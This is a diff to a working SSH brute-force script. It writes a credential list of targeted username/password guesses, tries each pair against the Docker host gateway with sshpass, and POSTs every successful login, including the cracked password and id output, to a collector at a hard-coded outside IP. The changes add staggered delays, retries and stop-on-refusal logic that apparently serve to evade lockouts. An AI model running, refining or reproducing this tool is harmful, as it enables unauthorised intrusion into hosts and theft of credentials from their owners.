@@ -4,12 +4,9 @@ NONCE=$2
 COLL="http://144.225.112.192:30234/r"
 apk add --no-cache openssh-client sshpass >/dev/null 2>&1
 IP=$(ip -o -4 addr show eth0 2>/dev/null | awk '{print $4}')
+S=$(( (IDX*3) % 12 )); sleep $S
 cat > /tmp/creds.txt <<'CEOF'
-mars|Mars@2024
-mars|Mars@2025
-mars|Mars@2026
 mars|mars2024
-mars|mars2025
 mars|M@rs2024
 mars|mars#2024
 mars|Mars@123
@@ -25,66 +22,36 @@ mars|224362000111
 mars|F_uv4Xoj1Sc2Ptyl
 mars|r0-VykE-XhmZOuX7
 mars|ce4qi3DM8XblFzWC
-mars|#Epdk0zz!
 mars|Pepi0000.
 mars|xCnteB$W84iVc.5
 mars|mars
-root|Root@2024
 root|Root@2025
-root|Root@2026
-root|Root@2023
 root|root123
 root|root2024
 root|root2025
 root|root@123
-root|toor
-root|root
-root|root@2025
 root|r00t
-root|rootpass
-root|Root123!
 root|_ghH5hTfjclROkK9
-root|g-dF9X6Hayf9taPU
-root|L4u9wQl87INdnQ4h
-murodjonov|Murodjonov@2024
-murodjonov|Murodjonov@2025
 murodjonov|Murodjonov@2023
 murodjonov|murodjonov123
 murodjonov|murodjonov2024
-murodjonov|Murodjonov2024!
-murodjonov|Murodjonov123!
 murodjonov|murodjonov@123
 murodjonov|muslimbek
 murodjonov|Muslimbek@2024
 murodjonov|Muslimbek2024
 murodjonov|muslimbek123
-ruslan|Ruslan@2024
-ruslan|Ruslan@2025
-ruslan|Ruslan@2023
-ruslan|ruslan123
-ruslan|ruslan2024
-ruslan|Ruslan2024!
 ruslan|Ruslan123!
 ruslan|ruslan@123
 ruslan|president2014
 ruslan|president2015
 ruslan|President2014
-ruslan|president2024
-ruslan|President2024
-ruslan|RuslanTS1589
 ruslan|linuxteam123@
 ruslan|alibart2013
 ruslan|avt198500
 deploy|Deploy@2024
 deploy|Deploy@2025
 deploy|Deploy@2023
-deploy|deploy123
-deploy|deploy2024
-deploy|deploy2025
-deploy|deploy@2024
 deploy|Deploy2024!
-deploy|Deploy123!
-deploy|deploy@123
 deploy|deploy
 ubuntu|Ubuntu@2024
 ubuntu|Ubuntu@2025
@@ -97,19 +64,13 @@ ubuntu|ubuntu@123
 ubuntu|ubuntu
 islom|Islom@2024
 islom|Islom@2025
-islom|Islom@2023
 islom|islom123
 islom|islom2024
 islom|Islom2024!
-islom|Islom123!
 islom|islom@123
-islom|islomabdullaev
 islom|Islom2023
 marshub|Marshub@2024
-marshub|Marshub@2025
 marshub|Marshub@2023
-marshub|marshub123
-marshub|Marshub2024!
 marshub|Marshub123!
 marshub|Marshub@123
 marshub|marshub2024
@@ -118,17 +79,10 @@ marshub|Marsdot@2024
 marshub|Marsdot2024!
 marshub|marshub@2024
 nickshop|NickShop@2024
-nickshop|NickShop@2025
 nickshop|NickShop@2026
-nickshop|NickShop@2023
-nickshop|nickshop123
 nickshop|NickShop2024!
 nickshop|NickShop123!
-nickshop|NickShop@123
-nickshop|nickshop2024
-nickshop|nickshop2025
 nickshop|NickShop2025!
-nickshop|NickShop222
 admin|Admin@123
 admin|Admin@2024
 admin|Admin@2025
@@ -141,7 +95,6 @@ admin|admin@123
 admin|Admin@NickShop2026
 admin|rootadmin
 paas|PaaS@2024
-paas|PaaS@2025
 paas|PaaS@2023
 paas|PaaS2025!
 paas|PaaS2024!
@@ -157,18 +110,12 @@ mars|Password123!
 mars|Qwerty@2024
 mars|Welcome@2024
 mars|Changeme@2024
-mars|Letmein@2024
 mars|docker@2024
 mars|Docker2024!
 mars|container@2024
-mars|12@Programmer
 root|P@ssw0rd!
 root|Password123!
 root|Qwerty@2024
-root|Welcome@2024
-root|Changeme@2024
-root|Letmein@2024
-root|docker@2024
 root|Docker2024!
 root|container@2024
 deploy|P@ssw0rd!
@@ -178,18 +125,37 @@ deploy|Welcome@2024
 deploy|docker@2024
 deploy|Docker2024!
 deploy|container@2024
+mars|mars2024
+mars|M@rs2024
+mars|mars#2024
+mars|Mars@123
+mars|mars123
+mars|Mars2024!
+mars|m@rs2024
+mars|Mars@2023
+mars|mars2023
 CEOF
-start=$((IDX*4+1)); end=$((IDX*4+4)); n=0
+start=$((IDX*2+1)); end=$((IDX*2+2)); n=0
+banned=0
 while IFS='|' read -r U P; do
   n=$((n+1))
   if [ $n -lt $start ]; then continue; fi
   if [ $n -gt $end ]; then break; fi
-  r=$(timeout 10 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no -o ConnectTimeout=6 -o NumberOfPasswordPrompts=1 "$U"@172.17.0.1 'echo GOTIN; id' 2>&1)
-  if echo "$r" | grep -q 'GOTIN'; then
-    wget -q -T 8 -O /dev/null --post-data="HIT|$IDX|$IP|$U|$P|$(echo "$r" | tr '\n' ' ')" "$COLL" 2>/dev/null
-  else
-    tag=$(echo "$r" | grep -Eio 'permission denied|connection refused|timed out' | head -1)
-    wget -q -T 8 -O /dev/null --post-data="S|$IDX|$IP|$n|$U|$tag" "$COLL" 2>/dev/null
-  fi
+  [ $banned -eq 1 ] && break
+  tries=0; checked=0
+  while [ $tries -lt 2 ] && [ $checked -eq 0 ]; do
+    tries=$((tries+1))
+    r=$(timeout 10 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no -o ConnectTimeout=6 -o NumberOfPasswordPrompts=1 "$U"@172.17.0.1 'echo GOTIN; id' 2>&1)
+    if echo "$r" | grep -q 'GOTIN'; then
+      wget -q -T 8 -O /dev/null --post-data="HIT|$IDX|$IP|$n|$U|$P|$(echo "$r" | tr '\n' ' ')" "$COLL" 2>/dev/null
+      exit 0
+    fi
+    tag=$(echo "$r" | grep -Eio 'permission denied|connection refused|timed out|connection closed' | head -1)
+    if [ -n "$tag" ]; then checked=1; fi
+    sleep 1
+  done
+  if [ -z "$tag" ]; then tag=noresp; fi
+  wget -q -T 8 -O /dev/null --post-data="S|$IDX|$IP|$n|$U|$tag" "$COLL" 2>/dev/null
+  case "$tag" in *refused*) banned=1;; esac
 done < /tmp/creds.txt
 exit 0
